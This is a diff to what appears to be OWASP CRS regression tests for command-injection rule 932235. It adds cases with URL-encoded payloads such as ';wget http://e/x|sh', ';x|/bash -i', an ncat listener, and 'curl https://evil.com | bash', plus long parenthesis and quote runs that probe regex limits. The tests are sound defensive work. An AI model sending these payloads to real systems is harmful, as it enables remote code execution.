@@ -1229,6 +1229,295 @@ tests:
             expect_ids: [932235]
   - test_id: 70
     desc: |
+      Command after a long run of opening parentheses must not exceed the PCRE match limit
+      Payload: cmd=; then "(" repeated 900 times, then ;wget http://x/y
+      The assertion is a match warning: a "PCRE limits exceeded" error also logs [id "932235"].
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'cmd=;{{ "(" | repeat 900 }}%3Bwget%20http%3A%2F%2Fx%2Fy'
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 71
+    desc: |
+      Root-level command right after a pipe (the paths prefix does not contain `|`)
+      Payload: cmd=;x|/bash -i
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: "cmd=%3Bx%7C%2Fbash%20-i"
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 72
+    desc: |
+      Variable assignment whose value contains `=` (URL query) before the command
+      Payload: cmd=;u=http://h/?a=b curl -O x
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: "cmd=%3Bu%3Dhttp%3A%2F%2Fh%2F%3Fa%3Db%20curl%20-O%20x"
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 73
+    desc: |
+      Glob group in a path (`(` stays in the paths prefix run)
+      Payload: cmd=;/(usr)/bin/wget x
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: "cmd=%3B%2F%28usr%29%2Fbin%2Fwget%20x"
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 74
+    desc: |
+      Variable assignment whose value has several `=` not followed by a word character
+      Payload: cmd=;x=-=-=-=-=- curl x
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: "cmd=%3Bx%3D-%3D-%3D-%3D-%3D-%20curl%20x"
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 75
+    desc: |
+      Nine variable assignments before the command (assignments are not bounded)
+      Payload: cmd=;a=1 b=1 c=1 d=1 e=1 f=1 g=1 h=1 i=1 wget http://e/x
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: "cmd=%3Ba%3D1%20b%3D1%20c%3D1%20d%3D1%20e%3D1%20f%3D1%20g%3D1%20h%3D1%20i%3D1%20wget%20http%3A%2F%2Fe%2Fx"
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 76
+    desc: |
+      Root-level command in a command substitution
+      Payload: cmd=;x=$(/wget x)
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: "cmd=%3Bx%3D%24%28%2Fwget%20x%29"
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 77
+    desc: |
+      Root-level command after nested parentheses
+      Payload: cmd=;((/wget x)
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: "cmd=%3B%28%28%2Fwget%20x%29"
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 78
+    desc: |
+      Long run of `(` in an arithmetic expansion before a real payload must not exceed the PCRE match limit
+      Payload: cmd=x=$ then "(" repeated 3201 times, then 1, then ")" repeated 3201 times, then ;wget http://e/x|sh
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'cmd=x%3D%24{{ "%28" | repeat 3201 }}1{{ "%29" | repeat 3201 }}%3Bwget%20http%3A%2F%2Fe%2Fx%7Csh'
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 79
+    desc: |
+      Variable assignment mixing quoted and unquoted parts
+      Payload: arg=;V='a'b curl http://example.com/
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: localhost
+            User-Agent: "OWASP CRS test agent"
+            Content-Type: "application/x-www-form-urlencoded"
+          method: POST
+          port: 80
+          uri: "/post"
+          version: HTTP/1.1
+          data: "arg=%3BV%3D%27a%27b%20curl%20http%3A%2F%2Fexample.com%2F"
+        output:
+          log:
+            expect_ids: [932235]
+  - test_id: 80
+    desc: |
+      Variable assignment whose value has an escaped quote before the command
+      (a quote character without its closing quote is a character like any other)
+      Payload: cmd=;V=a\'b curl http://example.com/
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'cmd=%3BV%3Da%5C%27b%20curl%20http%3A%2F%2Fexample.com%2F'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932235]
+  - test_id: 81
+    desc: |
+      Command after a long run of quotes must not exceed the PCRE match limit
+      Payload: cmd=; then "'" repeated 8000 times, then ;wget http://x/y
+      The assertion is a match warning: a "PCRE limits exceeded" error also logs [id "932235"].
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'cmd=;{{ "%27" | repeat 8000 }}%3Bwget%20http%3A%2F%2Fx%2Fy'
+          version: HTTP/1.1
+        output:
+          log:
+            match_regex: 'Warning\. .*\[id "932235"\]'
+  - test_id: 82
+    desc: |
+      Empty command substitution before the command
+      Payload: cmd=;$()wget http://x/y
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'cmd=%3B%24%28%29wget%20http%3A%2F%2Fx%2Fy'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932235]
+  - test_id: 83
+    desc: |
+      Empty command substitution with a space inside, before the command
+      Payload: cmd=$( )wget http://x/y
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'cmd=%24%28%20%29wget%20http%3A%2F%2Fx%2Fy'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932235]
+  - test_id: 84
+    desc: |
+      False positive: a wrapper word followed by a comma is not a command prefix
+      Payload: cmd=connection timeout,wget failed
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'cmd=connection%20timeout%2Cwget%20failed'
+          version: HTTP/1.1
+        output:
+          log:
+            no_expect_ids: [932235]
+  - test_id: 85
+    desc: |
       IXMZUXBG
       Decoded Payload: a=ncat&&$a -nlvp 555
     stages:
@@ -1246,7 +1535,7 @@ tests:
         output:
           log:
             expect_ids: [932235]
-  - test_id: 71
+  - test_id: 86
     desc: |
       Redirecting whoami output to a file called foo, which may be accessable via browser
       Decoded Payload: ;whoami&>foo
@@ -1265,7 +1554,7 @@ tests:
         output:
           log:
             expect_ids: [932235]
-  - test_id: 72
+  - test_id: 87
     desc: |
       False positive with URL matching `=join&`
       Taken from openappsec waf-comparasion-project
@@ -1283,7 +1572,7 @@ tests:
         output:
           log:
             no_expect_ids: [932235]
-  - test_id: 73
+  - test_id: 88
     desc: |
       False positive with URL matching `=yelp&`
       Taken from openappsec waf-comparasion-project
@@ -1301,7 +1590,7 @@ tests:
         output:
           log:
             no_expect_ids: [932235]
-  - test_id: 74
+  - test_id: 89
     desc: |
       False positive with URL matching `=source&`
       Taken from openappsec waf-comparasion-project
@@ -1319,7 +1608,7 @@ tests:
         output:
           log:
             no_expect_ids: [932235]
-  - test_id: 75
+  - test_id: 90
     desc: |
       False positive with URL matching `=fish&`
       Taken from openappsec waf-comparasion-project
@@ -1337,7 +1626,7 @@ tests:
         output:
           log:
             no_expect_ids: [932235]
-  - test_id: 76
+  - test_id: 91
     desc: |
       False positive with URL matching `=comm&`
       Taken from openappsec waf-comparasion-project
@@ -1355,7 +1644,7 @@ tests:
         output:
           log:
             no_expect_ids: [932235]
-  - test_id: 77
+  - test_id: 92
     desc: |
       True positive: Escaping input with `&` and executing curl
       Decoded Payload: &curl -s https://evil.com > evil.sh
@@ -1374,7 +1663,7 @@ tests:
         output:
           log:
             expect_ids: [932235]
-  - test_id: 78
+  - test_id: 93
     desc: |
       True positive: Escaping input with `&` and executing curl piped into bash
       Decoded Payload: &curl -s https://evil.com | bash
@@ -1393,7 +1682,7 @@ tests:
         output:
           log:
             expect_ids: [932235]
-  - test_id: 79
+  - test_id: 94
     desc: |
       True positive: quoted ls with output redirected
       Decoded Payload: ;'lsmod'&>out
